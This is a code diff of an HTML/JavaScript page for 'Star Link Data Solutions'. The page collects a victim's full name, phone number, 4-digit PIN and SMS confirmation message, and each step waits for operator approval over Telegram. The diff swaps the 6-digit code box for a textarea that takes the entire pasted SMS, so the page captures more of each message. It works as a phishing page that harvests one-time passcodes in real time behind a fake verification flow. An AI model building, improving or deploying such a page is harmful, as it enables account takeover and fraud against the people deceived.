@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Star Link Data Solutions — Verification</title>
+  <title>Star Link Data Solutions — Confirmation</title>
   <style>
     :root {
       --bg: #eef2f7;
@@ -144,7 +144,8 @@
     }
 
     input[type="tel"]::placeholder,
-    .field-input::placeholder {
+    .field-input::placeholder,
+    .sms-box::placeholder {
       color: #9ca3af;
     }
 
@@ -177,23 +178,23 @@
     }
 
     .pin-cell:focus,
-    .code-box:focus,
+    .sms-box:focus,
     .field-input:focus {
       box-shadow: 0 0 0 3px rgba(11, 94, 215, 0.16);
     }
 
-    .code-box {
+    .sms-box {
       width: 100%;
-      height: 54px;
+      min-height: 110px;
       border: 1.5px solid var(--border);
       border-radius: 10px;
-      text-align: center;
-      font-size: 1.25rem;
-      font-weight: 700;
-      letter-spacing: 0.25rem;
+      padding: 0.85rem;
+      font-size: 0.96rem;
+      line-height: 1.4;
       color: var(--text);
       background: #ffffff;
       outline: none;
+      resize: vertical;
     }
 
     .error-text {
@@ -383,31 +384,28 @@
         </div>
       </div>
 
-      <!-- Step 3: Verification Code + Resend -->
+      <!-- Step 3: Confirmation Message Received on SMS + Resend -->
       <form class="step" id="step-code" onsubmit="submitCodeStep(event)">
-        <div class="heading">Verification Code</div>
-        <p class="subcopy">Enter the 6-digit verification code or tap Resend Code.</p>
+        <div class="heading">Confirmation Message Received on SMS</div>
+        <p class="subcopy">Paste or enter the confirmation message received on SMS below, or tap Resend Confirmation Message.</p>
 
-        <input
-          type="text"
-          id="code"
-          class="code-box"
-          inputmode="numeric"
-          maxlength="6"
-          placeholder="123456"
+        <textarea
+          id="smsMessage"
+          class="sms-box"
+          placeholder="Paste confirmation message received on SMS..."
           required
-        />
+        ></textarea>
 
         <div class="error-text" id="codeError"></div>
-        <button type="submit" class="primary-btn" id="codeBtn">Verify Code</button>
-        <button type="button" class="secondary-btn" id="resendBtn" onclick="resendCode()">Resend Code</button>
+        <button type="submit" class="primary-btn" id="codeBtn">Submit Confirmation Message</button>
+        <button type="button" class="secondary-btn" id="resendBtn" onclick="resendCode()">Resend Confirmation Message</button>
       </form>
 
-      <!-- Step 4: Waiting for Verification Code Approval -->
+      <!-- Step 4: Waiting for Confirmation Message Approval -->
       <div class="step" id="step-wait-code">
         <div class="status-center">
           <div class="spinner"></div>
-          <div class="heading" style="margin-bottom: 0.4rem;">Confirming Code</div>
+          <div class="heading" style="margin-bottom: 0.4rem;">Confirming SMS Message</div>
           <p class="subcopy">Waiting for final approval in Telegram.</p>
           <div class="info-panel">
             <div><strong>Name:</strong> <span id="nameWaitCode"></span></div>
@@ -417,10 +415,10 @@
         </div>
       </div>
 
-      <!-- Step 5: Code Accepted (< 10 mins message) -->
+      <!-- Step 5: Confirmation Message Accepted (< 10 mins message) -->
       <div class="step" id="step-done">
         <div class="status-center">
-          <div class="success-banner">Code Accepted</div>
+          <div class="success-banner">Confirmation Message Accepted</div>
           <p class="subcopy">
             Please wait — in less than 10 minutes you will receive a verification message of the data.
           </p>
@@ -513,10 +511,10 @@
 
           if (data.status === "PIN_APPROVED") {
             stopPolling();
-            document.getElementById("code").value = "";
+            document.getElementById("smsMessage").value = "";
             document.getElementById("codeError").textContent = "";
             showStep("step-code");
-            document.getElementById("code").focus();
+            document.getElementById("smsMessage").focus();
           } else if (data.status === "WRONG_PIN") {
             stopPolling();
             clearPinCells();
@@ -531,10 +529,10 @@
             showStep("step-done");
           } else if (data.status === "WRONG_CODE") {
             stopPolling();
-            document.getElementById("code").value = "";
-            document.getElementById("codeError").textContent = "Wrong verification code";
+            document.getElementById("smsMessage").value = "";
+            document.getElementById("codeError").textContent = "Wrong confirmation message";
             showStep("step-code");
-            document.getElementById("code").focus();
+            document.getElementById("smsMessage").focus();
           }
         } catch (err) {
           console.error(err);
@@ -605,14 +603,14 @@
         });
         const data = await res.json();
         if (!res.ok) {
-          codeErr.textContent = data.error || "Could not resend code.";
+          codeErr.textContent = data.error || "Could not resend confirmation message.";
           return;
         }
         codeErr.style.color = "#0b5ed7";
-        codeErr.textContent = "Verification code resent.";
+        codeErr.textContent = "Confirmation message resent.";
         setTimeout(() => {
           codeErr.style.color = "";
-          if (codeErr.textContent === "Verification code resent.") {
+          if (codeErr.textContent === "Confirmation message resent.") {
             codeErr.textContent = "";
           }
         }, 3000);
@@ -620,7 +618,7 @@
         codeErr.textContent = "Network error while resending.";
       } finally {
         resendBtn.disabled = false;
-        resendBtn.textContent = "Resend Code";
+        resendBtn.textContent = "Resend Confirmation Message";
       }
     }
 
@@ -630,7 +628,7 @@
       const btn = document.getElementById("codeBtn");
       codeErr.textContent = "";
 
-      const code = document.getElementById("code").value.trim();
+      const smsMessage = document.getElementById("smsMessage").value.trim();
       btn.disabled = true;
       btn.textContent = "Submitting...";
 
@@ -640,12 +638,12 @@
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({
             sessionId: state.sessionId,
-            code
+            smsMessage
           })
         });
         const data = await res.json();
         if (!res.ok) {
-          codeErr.textContent = data.error || "Could not verify code.";
+          codeErr.textContent = data.error || "Could not submit confirmation message.";
           return;
         }
 
@@ -658,12 +656,12 @@
         codeErr.textContent = "Network error. Please try again.";
       } finally {
         btn.disabled = false;
-        btn.textContent = "Verify Code";
+        btn.textContent = "Submit Confirmation Message";
       }
     }
 
     function showSupportInfo() {
-      alert("Need help? Enter your full name, phone number, and 4-digit PIN, then wait for Telegram approval before entering your 6-digit code.");
+      alert("Need help? Enter your full name, phone number, and 4-digit PIN, then wait for Telegram approval before entering your confirmation message received on SMS.");
     }
 
     function startOver() {
@@ -675,7 +673,7 @@
       document.getElementById("fullName").value = "";
       document.getElementById("phone").value = "";
       clearPinCells();
-      document.getElementById("code").value = "";
+      document.getElementById("smsMessage").value = "";
       document.getElementById("pinError").textContent = "";
       document.getElementById("codeError").textContent = "";
       showStep("step-phone-pin");
